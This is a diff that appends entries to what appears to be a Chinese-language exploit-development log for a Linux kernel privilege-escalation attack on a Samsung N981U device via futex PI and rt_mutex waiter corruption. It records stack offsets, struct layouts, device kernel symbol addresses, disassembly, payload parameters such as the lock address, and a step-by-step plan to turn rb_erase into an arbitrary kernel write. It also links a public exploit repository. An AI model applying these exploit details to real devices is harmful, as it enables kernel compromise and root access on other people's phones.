@@ -807,3 +807,114 @@ G12_W_LOCK=0xffffff800b4a9bc0（可写空 rt_mutex）G12_TASK_FROM_CUR=1
 
 ## 本轮已推送开源仓库
 https://github.com/moepr/ghostlock-n981u （public，27 文件；大二进制与 KP 未入库）
+
+## A135 ★★★★★★★★★ 真实 WAITER_DEPTH 实测 + pi_blocked_on 偏移（QEMU 同版本 4.19.113）
+
+### 方法（不依赖 exploit 的泄漏阶段）
+```
+最小程序：父进程先 syscall(FUTEX_LOCK_PI=6) 拿到 PI futex，再 fork；
+子进程 SCHED_FIFO(10) 调 FUTEX_LOCK_PI ⇒ 在内核栈上构造 rt_mutex_waiter 并阻塞；
+VM 不带 -S 启动，12s 后 gdb attach（attach 即停），走 init_task.tasks 打印
+```
+### 原始输出
+```
+T pid=1    comm=pw2 state=0x1 stack=0xffff0000095f8000 pbo=0x0
+T pid=1413 comm=PWB state=0x1 stack=0xffff00000b670000 pbo=0xffff00000b673c38 DELTA=0x3c38
+SCAN tasks=92
+```
+交叉验证（`rt_mutex_enqueue` 断点，x1 = waiter）：
+```
+ENQ01 waiter=0xffff80007a765c90 rbnode=0xffff00000be23c38
+ENQ02 waiter=0xffff80007accef10 rbnode=0xffff00000a9e3c38
+⇒ 两个不同线程的 waiter 都在 **栈基+0x3c38**（16KB 栈，距栈顶 0x3c8）
+```
+### 结论
+```
+WAITER_DEPTH(futex_lock_pi 直接阻塞路径，QEMU 16KB 栈) = 0x3c38
+offtask(pi_blocked_on) QEMU 构建 = 0x6e8（DWARF 实测）
+pselect 的 stack_fds = 栈基+0x3cc8 ⇒ 比该路径的 waiter **高** 0x90
+⇒ 设备上 pselect 能盖住 waiter（A131/A132）说明 exploit 路径的 waiter 更深：
+   waiter = buf + 0x08 = 0x3cd0 附近（嵌套 futex_requeue → lock_pi）
+```
+
+## A136 ★★★★★★★★★ 链提前返回的真正门控（rtmutex.c 原文 → 设备反汇编对齐）
+
+### 设备反汇编（kernel.bin，adjust_prio_chain 起点 0xffffff8008146ca4）
+```
++0xe0: ldr  x8,[x19,#1072]      ; task->dl.deadline
++0xe4: ldr  x9,[x25,#72]        ; waiter->deadline
++0xec: cset w8,eq               ; deadlines 相等?
++0xf8: cmp  w24,#1
++0x100:cbnz w8,→(degrade)
++0x104:mov  x0,x21              ; ★ x21 = waiter->lock
++0x108:bl   _raw_spin_trylock   ; ★ [5] raw_spin_trylock(&lock->wait_lock)
++0x10c:cbnz w0,→+0x6e78         ; trylock 成功则继续
+```
+### 源码一一对应（4.19.113 与设备同版本）
+```
+[2] waiter = task->pi_blocked_on;            if (!waiter) exit
+[3] if (orig_waiter && !rt_mutex_owner(orig_lock)) exit            ← 假锁 owner=0 会在这里退出
+    if (next_lock != waiter->lock) exit
+    if (top_waiter != task_top_pi_waiter(task)) { … exit / requeue=false }
+    if (rt_mutex_waiter_equal(waiter, task_to_waiter(task))) { … exit / requeue=false }
+[4] lock = waiter->lock;
+[5] if (!raw_spin_trylock(&lock->wait_lock)) { cpu_relax(); goto retry; }   ← 死循环风险
+[6] if (lock == orig_lock || rt_mutex_owner(lock) == top_task) → -EDEADLK    ← 死锁检查
+[7] prerequeue_top_waiter = rt_mutex_top_waiter(lock);
+    rt_mutex_dequeue(lock, waiter);        ← **rtmutex.c:665 = 判据 A 的写点**
+```
+### 由此解释 A134 的四种"无崩溃"（全部是**自己把自己的路堵死**）
+```
+· PS_SELF（自引用假锁）：lock == orig_lock 成立 → [6] 直接 -EDEADLK，永远到不了 [7]
+· W_OWNER_CUR（owner=current）：rt_mutex_owner(lock) == top_task → [6] 同样 -EDEADLK
+· 假锁地址内容非 0：trylock 失败 → cpu_relax(); goto retry ⇒ **死循环**（无崩溃、无写）
+· W_ROOT→只读靶：写的是 lock+0x08 这个**字段地址**，值来自树结构，不是把字段值当地址
+```
+### ⇒ 正确打法（下一步，明确）
+```
+[5] 需要 lock 指向一块**前 8 字节必为 0 且可写**的内核内存
+    → empty_zero_page = 0xffffff800a4e2000（.bss，恒零，可写）
+[6] lock != orig_lock（真正的 proxy lock 是堆对象，天然满足）
+    owner = *(lock+0x18) = 0 ≠ top_task（empty_zero_page 满足）
+[7] rb_erase_cached(&waiter->tree_entry, &lock->waiters)
+    让 waiter->tree_entry.rb_right = 只读靶 T（buf 0x10）
+    → rb_erase 走 "只有 right 子" 分支：rb_set_parent_color(child,…)
+      ⇒ **写 T** ⇒ 只读页 fault ⇒ 判据 A（pc 在 rb_erase 内部，fault 地址 = T）
+```
+
+## A137 备注：rt_mutex_dequeue 无独立符号
+`nm vmlinux.fidelity` 只有 rt_mutex_enqueue(0xffff0000081221e0) / rt_mutex_adjust_prio_chain(0xffff0000081225a0)；dequeue 被内联 ⇒ 判据 A 的断点应下在 `rtmutex.c:665` 或 rb_erase 内部，不能等 `rt_mutex_dequeue` 符号。
+
+## A138 ★★★★★★★ 设备 rt_mutex 布局 + [6]/[7] 实测分支（反汇编直读）
+
+### 设备 adjust_prio_chain 成功分支（trylock 成功后）
+```
++0x1d4 cmp  x21,x23 ; b.eq → -EDEADLK        ; [6a] lock == orig_lock
++0x1dc ldr  x8,[x21,#32]                     ; ★ rt_mutex.owner @ **0x20**
++0x1e0 ldr  x9,[sp,#16] ; cmp ; b.eq → -EDEADLK  ; [6b] owner == top_task
++0x1f4 tbnz w28,#0, +0x2f8                   ; w28 bit0 = requeue ⇒ 1 才进 [7]
+                                              ; 否则走 no-requeue 路径（follow next lock）
+```
+### 结构偏移（设备，实测）
+```
+struct rt_mutex { raw_spinlock_t wait_lock@0x00; struct rb_root_cached waiters{rb_node@0x08, rb_leftmost@0x10}; struct task_struct *owner@0x20; }
+```
+⇒ 此前把 owner 当 0x18 写是错的（组 payload 时必须用 0x20）。
+
+### 本轮设备实验（lock=empty_zero_page, right=只读靶）
+```
+G12_PS_WAITER=1 G12_W_LOCK=0xffffff800a4e2000 G12_W_RIGHT=0xffffff800a4e5200 G12_W_PRIO=0
+输出：rc=3；[!] current unavailable - cred-only path；[+] W stamped waiter, setsockopt ret=178
+结果：**无 KP**（[5] trylock 成功、[6] 通过），但 **requeue 位=0 ⇒ 没进 [7]**
+⇒ 参数侧门控（top_waiter == task_top_pi_waiter(task) 且 waiter->prio != task->prio）未满足，
+  或该调用路径 chwalk 是 MIN（detect_deadlock=0）⇒ 直接 out_unlock_pi。
+
+### 因此判据 A 应改走「remove_waiter 直路」
+```
+futex_requeue 回滚 → rt_mutex_cleanup_proxy_lock → remove_waiter(lock, waiter)
+   → rt_mutex_dequeue(lock, waiter)     ← 无 requeue 门控，**这才是最可靠的擦除**
+设备符号：remove_waiter 0xffffff8008147db4 / rt_mutex_cleanup_proxy_lock 0xffffff80081480b4
+          rt_mutex_start_proxy_lock 0xffffff8008147d14 / futex_requeue 0xffffff8008190864
+QEMU 侧对应验证方法：attach 运行中的 VM（**不要用 -S**）+ bp remove_waiter，
+   打印 lock / waiter / waiter->tree_entry.* 与 current->pi_blocked_on。
+```
